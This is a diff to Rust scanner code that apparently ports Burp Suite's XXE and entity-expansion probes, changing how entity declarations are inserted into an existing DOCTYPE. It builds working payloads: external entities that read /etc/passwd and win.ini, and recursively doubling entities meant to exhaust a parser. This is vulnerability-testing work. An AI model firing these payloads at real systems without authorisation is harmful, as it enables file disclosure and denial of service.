@@ -3,16 +3,94 @@
 
 use super::*;
 
-/// burp.Zge7.ZC: the XXE DOCTYPE variants. 0 = win.ini, 1 = passwd, and the
-/// negative controls 2/3 point at the non-existent `…X` files.
-pub fn xxe_doctype(entity: &str, variant: u8) -> String {
+/// burp.Zge7.ZC: the declaration of the XXE variants. 0 = win.ini, 1 =
+/// passwd, and the negative controls 2/3 point at the non-existent `…X` files.
+fn xxe_declaration(entity: &str, variant: u8) -> String {
     let target = match variant {
         1 => "file:///etc/passwd",
         2 => "file:///c:/windows/win.iniX",
         3 => "file:///etc/passwdX",
         _ => "file:///c:/windows/win.ini",
     };
-    format!("<!DOCTYPE foo [<!ENTITY {entity} SYSTEM \"{target}\"> ]>")
+    format!("<!ENTITY {entity} SYSTEM \"{target}\">")
+}
+
+/// The document type declaration of an XML document.
+struct Doctype {
+    /// Just after its `>`.
+    end: usize,
+    /// Just after the `[` of its internal subset, None without one.
+    subset: Option<usize>,
+}
+
+/// The DOCTYPE of `body`, looked for from `from` (white space, comments and
+/// processing instructions may come first). None when there is none or it
+/// does not end.
+fn find_doctype(body: &str, from: usize) -> Option<Doctype> {
+    let past = |at: usize, end: &str| body[at..].find(end).map(|x| at + x + end.len());
+    let mut i = from;
+    loop {
+        let rest = body[i..].trim_start();
+        i = body.len() - rest.len();
+        if rest.starts_with("<!--") {
+            i = past(i + 4, "-->")?;
+        } else if rest.starts_with("<?") {
+            i = past(i, "?>")?;
+        } else if rest.starts_with("<!DOCTYPE") {
+            break;
+        } else {
+            return None;
+        }
+    }
+    let b = body.as_bytes();
+    let (mut subset, mut inside) = (None, false);
+    i += "<!DOCTYPE".len();
+    while i < b.len() {
+        match b[i] {
+            q @ (b'"' | b'\'') => {
+                i += 1 + b[i + 1..].iter().position(|&c| c == q)? + 1;
+                continue;
+            }
+            b'<' if b[i..].starts_with(b"<!--") => {
+                i = past(i + 4, "-->")?;
+                continue;
+            }
+            b'<' if b[i..].starts_with(b"<?") => {
+                i = past(i, "?>")?;
+                continue;
+            }
+            b'[' if subset.is_none() => {
+                subset = Some(i + 1);
+                inside = true;
+            }
+            b']' => inside = false,
+            b'>' if !inside => return Some(Doctype { end: i + 1, subset }),
+            _ => {}
+        }
+        i += 1;
+    }
+    None
+}
+
+/// `head`, the start of a document up to an insertion point, with entity
+/// `declarations` added: in the DOCTYPE it has, first in its internal subset
+/// (a document may have only one DOCTYPE, #1837), else in Burp's own
+/// `<!DOCTYPE foo [...]>` at the document position `doc`.
+fn declare(head: &str, doc: usize, declarations: &str) -> String {
+    match find_doctype(head, doc) {
+        Some(Doctype {
+            subset: Some(at), ..
+        }) => format!("{}{declarations}{}", &head[..at], &head[at..]),
+        Some(Doctype { end, subset: None }) => {
+            let at = end - 1;
+            format!("{} [{declarations}]{}", &head[..at], &head[at..])
+        }
+        None => format!(
+            "{}<!DOCTYPE foo [{declarations} ]>{}",
+            &head[..doc],
+            &head[doc..]
+        ),
+    }
 }
 
 /// burp.Zmku.ZY: where the DOCTYPE goes. Leading whitespace is skipped, and
@@ -61,19 +139,20 @@ pub fn xml_value_points(body: &str, from: usize, max: usize) -> Vec<(usize, usiz
 }
 
 /// burp.Zmku.Zs + Zmku.ZW: the body actually probed and its points. With no
-/// element value, Burp inserts `<data></data>` at the DOCTYPE position and
-/// uses its empty value.
+/// element value, Burp inserts `<data></data>` at the DOCTYPE position (here
+/// after the DOCTYPE the body has) and uses its empty value.
 pub fn xxe_points(body: &str) -> (String, usize, Vec<(usize, usize)>) {
     let doc = xml_doc_start(body);
-    let points = xml_value_points(body, doc, 10);
+    let content = find_doctype(body, doc).map_or(doc, |d| d.end);
+    let points = xml_value_points(body, content, 10);
     if !points.is_empty() {
         return (body.to_string(), doc, points);
     }
-    let base = format!("{}<data></data>{}", &body[..doc], &body[doc..]);
-    (base, doc, vec![(doc + 6, doc + 6)])
+    let base = format!("{}<data></data>{}", &body[..content], &body[content..]);
+    (base, doc, vec![(content + 6, content + 6)])
 }
 
-/// burp.Zge7.Ze: DOCTYPE at the document position, then the original value
+/// burp.Zge7.Ze: the declaration at the document position, then the original value
 /// (Zsif.ZT0) followed by the entity reference in place of the value range.
 pub fn xxe_probe_at(
     base: &str,
@@ -84,27 +163,25 @@ pub fn xxe_probe_at(
 ) -> String {
     let (vs, ve) = point;
     format!(
-        "{}{}{}{}&{entity};{}",
-        &base[..doc],
-        xxe_doctype(entity, variant),
-        &base[doc..vs],
+        "{}{}&{entity};{}",
+        declare(&base[..vs], doc, &xxe_declaration(entity, variant)),
         &base[vs..ve],
         &base[ve..]
     )
 }
 
-/// burp.Zgij.java:108-150: the DOCTYPE whose first entity is the seed and
-/// whose following `depth` entities each reference the preceding one twice,
-/// so the top reference expands to the seed repeated 2^depth times.
-pub fn entity_expansion_doctype(name: &str, seed: &str, depth: usize) -> String {
-    let mut decl = format!("<!DOCTYPE foo [<!ENTITY {name}0 \"{seed}\">");
+/// burp.Zgij.java:108-150: the declarations whose first entity is the seed
+/// and whose following `depth` entities each reference the preceding one
+/// twice, so the top reference expands to the seed repeated 2^depth times.
+pub fn entity_expansion_declarations(name: &str, seed: &str, depth: usize) -> String {
+    let mut decl = format!("<!ENTITY {name}0 \"{seed}\">");
     for d in 1..=depth {
         decl.push_str(&format!(
             "<!ENTITY {name}{d} \"&{name}{prev};&{name}{prev};\">",
             prev = d - 1
         ));
     }
-    format!("{decl} ]>")
+    decl
 }
 
 /// The response marker for a successful expansion at `depth`.
@@ -112,7 +189,7 @@ pub fn entity_expansion_marker(seed: &str, depth: usize) -> String {
     seed.repeat(1 << depth)
 }
 
-/// The Zgij probe: DOCTYPE at the document position and the original value
+/// The Zgij probe: the declarations at the document position and the original value
 /// followed by the top entity reference, the xxe_probe_at shape
 /// (burp.Zgij.java:66-71: "the insertion also contains &<entity>;").
 pub fn expansion_probe_at(
@@ -125,10 +202,12 @@ pub fn expansion_probe_at(
 ) -> String {
     let (vs, ve) = point;
     format!(
-        "{}{}{}{}&{name}{depth};{}",
-        &base[..doc],
-        entity_expansion_doctype(name, seed, depth),
-        &base[doc..vs],
+        "{}{}&{name}{depth};{}",
+        declare(
+            &base[..vs],
+            doc,
+            &entity_expansion_declarations(name, seed, depth)
+        ),
         &base[vs..ve],
         &base[ve..]
     )
